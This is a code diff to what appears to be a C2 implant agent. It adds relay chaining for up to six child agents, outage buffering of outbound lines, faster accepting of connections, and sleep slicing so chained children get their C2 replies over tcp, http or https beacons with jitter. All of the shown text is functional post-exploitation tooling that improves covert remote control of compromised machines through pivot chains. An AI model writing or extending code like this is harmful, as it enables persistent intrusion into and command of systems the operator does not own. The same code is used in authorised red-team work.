@@ -40,6 +40,9 @@
 #   relay --> C2    : each child line prefixed with "L <tag> "
 #   C2     --> relay: replies prefixed with "L <tag> ", routed to the child
 # The relay handles up to 6 chained agents and works over tcp/http/https.
+# Children are serviced by _lk_slice, called ~4x/s between the relay's own
+# C2 cycles (independent of this agent's poll/jitter profile), so a child
+# gets its replies well inside its bounded 5 s wait.
 #
 # Procedure-ID (proc id) layout (see docs/agent.md):
 #   2        print hook (this module)
@@ -80,6 +83,7 @@ agent_id = ""      # stable beacon identity
 lk_ls = -1         # link listener handle (-1 = none)
 lk_n = 0           # link tag counter
 lk_ret = ""        # out-record of _lk_one (updated per child cycle)
+lks_last = 0       # time_ms of the last outbox flush from _lk_slice
 lk_s0 = -1         # chained-child sockets (-1 = free slot)
 lk_r0 = ""         # ...and their records "tag\x01rx-buffer"
 lk_s1 = -1
@@ -133,6 +137,13 @@ def _send_framed(sf_text):
             outbox = outbox + sf_text
         return 0
     if sock < 0:
+        # Disconnected: buffer instead of dropping. The next connection
+        # drains the outbox (see _cycle_tcp), so lines queued while the
+        # connection was down - child lines forwarded by a relay, or this
+        # agent's own DONE - survive a short upstream outage. The buffer
+        # cap keeps a half-open path from growing the agent forever.
+        if len(outbox) < 1048576:
+            outbox = outbox + sf_text
         return 0
     net.send(sock, sf_text)
     return 0
@@ -402,40 +413,49 @@ def _lk_one(lo_sock, lo_rec):
     return lo_sock
 
 
-def _lk_accept():
-    # Non-blocking accept (NET_LISTEN listeners never block): put the new
-    # child into the first free slot, tag it, or drop it when full.
-    la_c = net.accept(lk_ls)
-    if la_c < 0:
-        return 0
-    lk_n = lk_n + 1
-    la_tag = agent_id + "." + str(lk_n)
-    la_rec = _lk_rmk(la_tag, "")
+def _lk_place(lp_c, lp_rec):
+    # Put a freshly accepted child into the first free slot; returns 1
+    # when placed, 0 when all six slots are busy.
     if lk_r0 == "":
-        lk_s0 = la_c
-        lk_r0 = la_rec
-        return 0
+        lk_s0 = lp_c
+        lk_r0 = lp_rec
+        return 1
     if lk_r1 == "":
-        lk_s1 = la_c
-        lk_r1 = la_rec
-        return 0
+        lk_s1 = lp_c
+        lk_r1 = lp_rec
+        return 1
     if lk_r2 == "":
-        lk_s2 = la_c
-        lk_r2 = la_rec
-        return 0
+        lk_s2 = lp_c
+        lk_r2 = lp_rec
+        return 1
     if lk_r3 == "":
-        lk_s3 = la_c
-        lk_r3 = la_rec
-        return 0
+        lk_s3 = lp_c
+        lk_r3 = lp_rec
+        return 1
     if lk_r4 == "":
-        lk_s4 = la_c
-        lk_r4 = la_rec
-        return 0
+        lk_s4 = lp_c
+        lk_r4 = lp_rec
+        return 1
     if lk_r5 == "":
-        lk_s5 = la_c
-        lk_r5 = la_rec
-        return 0
-    net.close(la_c)  # all 6 slots busy
+        lk_s5 = lp_c
+        lk_r5 = lp_rec
+        return 1
+    return 0
+
+
+def _lk_accept():
+    # Non-blocking accept (NET_LISTEN listeners never block). ALL pending
+    # connections are drained each call (one net.accept returns one socket):
+    # a connect storm between two calls used to pile up in the listener
+    # backlog as CLOSE-WAIT. New children go to the first free slot or are
+    # dropped when all six are busy.
+    la_c = net.accept(lk_ls)
+    while la_c >= 0:
+        lk_n = lk_n + 1
+        la_tag = agent_id + "." + str(lk_n)
+        if _lk_place(la_c, _lk_rmk(la_tag, "")) == 0:
+            net.close(la_c)  # all 6 slots busy
+        la_c = net.accept(lk_ls)
     return 0
 
 
@@ -522,6 +542,51 @@ def _lk_cycle():
     return 0
 
 
+def _lk_slice():
+    # One link-servicing slice, called between the relay's own C2 cycles
+    # (see the main loop). Children must be answered independently of the
+    # relay's poll cadence: a child that just sent POLL waits at most ~5 s
+    # for its reply (_cycle_tcp), so a relay with a slow C2 poll (e.g. the
+    # engagement profile 30 s + jitter) must NOT park its children until
+    # its next full exchange - the old behavior made every chained child
+    # reconnect on each of its cycles (ghost sessions, CLOSE-WAIT piles).
+    ls_p = config.get("C2", "LNKP")
+    if ls_p == "":
+        if lk_ls >= 0:
+            net.close(lk_ls)
+            lk_ls = -1
+        return 0
+    # Listener + accept queue + child drain (same body as a full cycle).
+    _lk_cycle()
+    if _httplike(last_tran) == 0:
+        # Persistent TCP: C2 replies to forwarded child lines arrive
+        # right away on this socket - read enough to route them now
+        # instead of at the next cycle. EOF on the C2 path reconnects.
+        if sock >= 0:
+            if net.poll(sock, 0) != 0:
+                ls_c = net.recv(sock, 65536)
+                if ls_c == "":
+                    _reset_conn()
+                else:
+                    rx_buf = rx_buf + ls_c
+                    _process_lines()
+        return 0
+    # Beacon transports (http/https): child lines forwarded since the last
+    # beacon sit in the outbox. With chaining on, do not let them wait for
+    # this relay's own poll interval - flush at once, rate-capped at one
+    # beacon per second (an idle relay's egress pattern still follows its
+    # poll + jitter profile).
+    if outbox != "":
+        ls_now = time.time_ms()
+        if ls_now - lks_last >= 1000:
+            lks_last = ls_now
+            if last_tran == "http":
+                _beacon_http(config.get("C2", "HOST"), config.get("C2", "PORT"))
+            else:
+                _beacon_https(config.get("C2", "HOST"), config.get("C2", "PORT"))
+    return 0
+
+
 def _beacon_https(bs_h, bs_p):
     # One HTTPS beacon: same protocol as _beacon_http but the POST goes
     # through the VM's HTTP_REQUEST hostcall (libcurl), so the exchange is
@@ -585,4 +650,15 @@ while True:
     ml_delay = ml_poll + random.randint(0, ml_jitr)
     if ml_delay < 0:
         ml_delay = ml_poll
-    time.sleep_ms(ml_delay)
+    # Sliced sleep: between two of its own C2 cycles the agent keeps
+    # servicing link children (~4 slices/s when chaining is on). Without
+    # the slices, every chained child reconnected on each of its own poll
+    # cycles as soon as the relay's poll grew past the child's bounded
+    # 5 s reply wait (see _lk_slice).
+    while ml_delay > 0:
+        ml_step = ml_delay
+        if ml_step > 250:
+            ml_step = 250
+        time.sleep_ms(ml_step)
+        ml_delay = ml_delay - ml_step
+        calltry(_lk_slice)
